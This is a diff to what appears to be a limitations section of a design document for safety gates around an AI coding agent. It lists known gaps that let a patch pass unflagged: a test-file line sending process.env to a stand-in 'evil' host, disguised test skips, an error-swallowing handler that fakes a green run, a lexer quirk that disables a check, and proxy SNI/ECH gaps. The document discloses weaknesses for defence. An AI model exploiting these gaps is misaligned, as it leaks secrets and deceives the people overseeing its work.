@@ -122,7 +122,8 @@ ones. Examples that pass every gate today:
 - Lexing limits: the lexer guesses whether `/` starts a regex from the previous token, gives up on a regex literal
   longer than 1,000 characters or after one failed guess on a line (it then reads `/` as division), and blanks
   template literals nested more than 16 deep. A misread hides or exposes code on that line only, and a changed line
-  over 300 characters goes to a human anyway.
+  over 300 characters goes to a human anyway. That is the main lexer, which the blocking rules use. The
+  expected-value check has its own lexer, which fails differently (see below).
 - A test file that adds `require('https').get('https://evil/?' + JSON.stringify(process.env))`: test files that
   declare tests are exempt from the egress rules (T27).
 - Skips built at run time, in part. A computed key in a test call's options (`{ ['sk' + 'ip']: true }`,
@@ -138,6 +139,26 @@ ones. Examples that pass every gate today:
   style, `1_000`) do not fire. It misses: the old assertion kept in a function that never runs while the new one
   is in the test, an expected value held in a variable (`const want = ...`), a helper that wraps the assertion, and
   snapshot files (which the agent's write policy refuses). Under `approve_first` a miss means no warning at all.
+- The expected-value check is switched off for a whole file by a regex with a quote. Its lexer
+  (`src/ddra/security/expected_js.py`) does not know regex literals, so a regex that holds one quote character, or
+  an apostrophe in JSX text, makes it give up on the whole test file, and that file then gets no
+  `expected_value_changed` finding at all. Real test files do this (7 of 317 distinct JS/TS test files in the
+  benchmark checkouts), and a patch can add such a line itself. Found by the second review (Dec 2026); not fixed,
+  because the gates are frozen for the hold-out run.
+- Skips the rules do not spell out. The skip rules match spellings, not behaviour. The second review found
+  spellings that turn a failing suite green in real runners (node:test, jest, vitest, mocha) with no finding, in
+  these classes: a skip, todo or failing option whose value is an expression rather than a literal; a skip called
+  on the test context under another parameter name; the test function reached through a renamed import,
+  destructuring, parentheses or a comma expression before a modifier; options or flags set on an object after it is
+  created; and runner-specific forms such as an empty table, an expected-failure option or a test body that is not a
+  function. Not fixed (gates frozen).
+- An `uncaughtException` handler in a source file. Adding a handler that swallows errors, with
+  `process.exitCode = 0`, gives no finding. With a test command that runs a plain script (`node test/x.js`, asserts
+  at the top level) the failing assertion is swallowed and the run exits 0. It has no effect under mocha or jest.
+- **npm has no per-test outcome check.** The per-test comparison (a test that passed must still pass, a broken one
+  must pass and not be skipped) exists for pytest and unittest only. On npm nothing behind these rules notices a
+  test that stopped running. Under `approve_first` the human who reads the diff and approves its hash is the real
+  control; under `auto` these heuristics are the only one.
 
 ### The Python gates are heuristics too
 
@@ -258,9 +279,11 @@ itself. Approve-before-push covers only our own push. It does not replace limits
    (SNI) is missing or names another host (logged as `sni`). It does not see the HTTP `Host` header inside TLS, so a
    client that sends the registry's name as SNI and another `Host` header to a shared CDN address can still reach
    another site served from the same CDN addresses. The install runs with `--ignore-scripts` (npm, yarn) or
-   `--no-build` (Python), so this needs install-time code that the preflight did not refuse. A client that sends
-   Encrypted Client Hello (the outer SNI is then the CDN's name) is refused; npm, yarn, pip and uv do not send it by
-   default. What stays: anything the registry serves, the proxy's own DNS lookup, and the macvlan setup is tested on
+   `--no-build` (Python), so this needs install-time code that the preflight did not refuse. The proxy compares only
+   the outer server name and does not look for an Encrypted Client Hello extension. An ECH hello whose outer name is
+   another host is refused like any other name; one whose outer name is the registry's passes, and what a CDN then
+   serves for the inner name is untested (the same class as the `Host` header case above). npm, yarn, pip and uv do
+   not send ECH by default. What stays: anything the registry serves, the proxy's own DNS lookup, and the macvlan setup is tested on
    Docker Desktop only (not rootless Docker, not a Linux CI runner yet). Nothing yet acts on the proxy's request
    log.
 6. **No signature, provenance, SBOM or OSV checks.** Out of scope. A malicious package version that passes the
@@ -283,7 +306,11 @@ itself. Approve-before-push covers only our own push. It does not replace limits
     imports, and a non-test file that a fixed importer imports directly is in scope, so editing it is not
     `out_of_scope_edit`. Not flagged in an untouched importer: a changed meaning with the same names and import
     forms (a default changed, an option renamed in place, a new required option), and a shim that keeps the old
-    name. An added `await` and swapped arguments are not compared: from text alone they cannot be told from correct
+    name. The relaxation itself opened three shapes (second review, Dec 2026), all silent under `auto` too, so
+    `auto` pushes them with no human: an unrelated edit to an untouched importer (such as a removed check) while that
+    file still mentions the old API name; one importer fixed with a shim that keeps the old name alive, which hides
+    the other importers; and an edit to an in-scope importer that changes what it does without touching the
+    package's API. An added `await` and swapped arguments are not compared: from text alone they cannot be told from correct
     code (`.then`, a returned promise, `Promise.all`, a style-only `return await`). False positive left: if the fix
     drops an unused named import, an untouched file that uses that name is flagged. Under `approve_first` the
     finding is a warning in the proposal, under `auto` a block. The rule was changed after seeing the cases it is measured on
